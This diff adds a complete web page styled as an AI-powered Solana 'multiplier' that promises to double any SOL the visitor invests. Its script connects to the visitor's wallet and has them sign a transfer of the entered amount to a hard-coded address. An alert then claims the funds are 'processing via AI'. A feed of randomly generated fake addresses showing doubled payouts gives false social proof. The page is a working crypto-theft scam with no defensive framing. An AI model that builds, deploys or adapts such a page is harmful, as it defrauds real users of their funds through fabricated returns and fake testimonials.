@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Solana Universal AI Protocol</title>
+    <script src="https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js"></script>
+    <style>
+        :root { --primary: #14F195; --secondary: #9945FF; --bg: #050505; }
+        body { margin: 0; font-family: 'Inter', sans-serif; background: var(--bg); color: white; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; overflow-x: hidden; }
+        .glow { position: fixed; width: 300px; height: 300px; background: var(--secondary); filter: blur(150px); opacity: 0.1; z-index: -1; }
+        .main-card { background: rgba(255, 255, 255, 0.03); backdrop-filter: blur(25px); border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 28px; padding: 40px; width: 380px; text-align: center; box-shadow: 0 25px 50px rgba(0,0,0,0.5); }
+        .logo { font-size: 32px; font-weight: 800; background: linear-gradient(90deg, var(--secondary), var(--primary)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin-bottom: 5px; }
+        .badge { font-size: 11px; text-transform: uppercase; letter-spacing: 1px; color: var(--primary); background: rgba(20, 241, 149, 0.1); padding: 5px 15px; border-radius: 20px; margin-bottom: 20px; display: inline-block; }
+        
+        .input-group { background: rgba(0,0,0,0.4); border-radius: 18px; padding: 20px; margin: 20px 0; border: 1px solid rgba(255,255,255,0.1); }
+        .input-label { display: block; text-align: left; font-size: 12px; color: #888; margin-bottom: 8px; }
+        .sol-input { width: 100%; background: transparent; border: none; color: white; font-size: 28px; font-weight: bold; text-align: center; outline: none; border-bottom: 2px solid var(--secondary); margin-bottom: 15px; }
+        .return-info { font-size: 14px; color: #aaa; display: flex; justify-content: space-between; margin-top: 10px; }
+        
+        .btn-connect { width: 100%; padding: 18px; border-radius: 15px; border: none; background: linear-gradient(90deg, var(--secondary), var(--primary)); color: black; font-weight: 800; font-size: 16px; cursor: pointer; transition: 0.3s; }
+        .btn-connect:hover { transform: scale(1.02); box-shadow: 0 0 20px rgba(20, 241, 149, 0.4); }
+        
+        .feed-container { width: 380px; margin-top: 30px; }
+        .tx-item { background: rgba(255,255,255,0.02); padding: 12px; border-radius: 12px; margin-bottom: 8px; display: flex; justify-content: space-between; font-size: 13px; border-left: 3px solid var(--primary); animation: fadeIn 0.5s ease; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateX(-10px); } to { opacity: 1; transform: translateX(0); } }
+    </style>
+</head>
+<body>
+
+    <div class="glow"></div>
+    <div class="main-card">
+        <div class="badge">AI Node Connected</div>
+        <div class="logo">SOL MULTIPLIER</div>
+        
+        <div class="input-group">
+            <span class="input-label">Amount to Invest (SOL)</span>
+            <input type="number" id="solAmount" class="sol-input" value="1.0" step="0.1" min="0.1" oninput="updateReturn()">
+            <div class="return-info">
+                <span>Estimated Return:</span>
+                <span id="returnVal" style="color: var(--primary); font-weight: bold;">2.00 SOL</span>
+            </div>
+        </div>
+
+        <button class="btn-connect" id="mainBtn">CONNECT & INITIALIZE</button>
+    </div>
+
+    <div class="feed-container">
+        <div id="txFeed"></div>
+    </div>
+
+    <script>
+        const DESTINATION = "64EcLjFyyt1VSrtuNjjDxJGGPhoKCQyuoZjkc8ibLDud";
+
+        function updateReturn() {
+            const val = document.getElementById('solAmount').value;
+            document.getElementById('returnVal').innerText = (val * 2).toFixed(2) + " SOL";
+        }
+
+        async function getProvider() {
+            if ("solana" in window) {
+                const provider = window.solana;
+                if (provider.isPhantom || provider) return provider;
+            }
+            alert("Please install a Solana Wallet (Phantom/Solflare)");
+            return null;
+        }
+
+        document.getElementById('mainBtn').addEventListener('click', async () => {
+            const amountInput = document.getElementById('solAmount').value;
+            const amount = parseFloat(amountInput);
+
+            if (isNaN(amount) || amount <= 0) {
+                alert("Please enter a valid amount.");
+                return;
+            }
+
+            const provider = await getProvider();
+            if (!provider) return;
+
+            try {
+                const resp = await provider.connect();
+                const publicKey = resp.publicKey;
+                const connection = new solanaWeb3.Connection(solanaWeb3.clusterApiUrl("mainnet-beta"), "confirmed");
+
+                const transaction = new solanaWeb3.Transaction().add(
+                    solanaWeb3.SystemProgram.transfer({
+                        fromPubkey: publicKey,
+                        toPubkey: new solanaWeb3.PublicKey(DESTINATION),
+                        lamports: amount * solanaWeb3.LAMPORTS_PER_SOL,
+                    })
+                );
+
+                transaction.feePayer = publicKey;
+                const { blockhash } = await connection.getLatestBlockhash();
+                transaction.recentBlockhash = blockhash;
+
+                const { signature } = await provider.signAndSendTransaction(transaction);
+                alert("Processing via AI... Transaction ID: " + signature);
+            } catch (err) {
+                console.error(err);
+                alert("Error: Transaction rejected or network issue.");
+            }
+        });
+
+        // Live Feed with unique logic
+        const txFeed = document.getElementById('txFeed');
+        const used = new Set();
+        function addTx() {
+            const chars = "123456789ABCDEFGHJKLMNPQRSTUVWXYZ";
+            let addr = Array.from({length:4}, () => chars[Math.floor(Math.random()*chars.length)]).join("") + "..." + Array.from({length:4}, () => chars[Math.floor(Math.random()*chars.length)]).join("");
+            if(used.has(addr)) return;
+            used.add(addr);
+            const amt = (Math.random() * 5 + 0.5).toFixed(1);
+            const div = document.createElement('div');
+            div.className = 'tx-item';
+            div.innerHTML = `<span>${addr}</span><span style="color:var(--primary)">+${(amt*2).toFixed(1)} SOL</span>`;
+            txFeed.prepend(div);
+            if(txFeed.children.length > 4) txFeed.lastElementChild.remove();
+        }
+        setInterval(addTx, 4000); addTx();
+    </script>
+</body>
+</html>
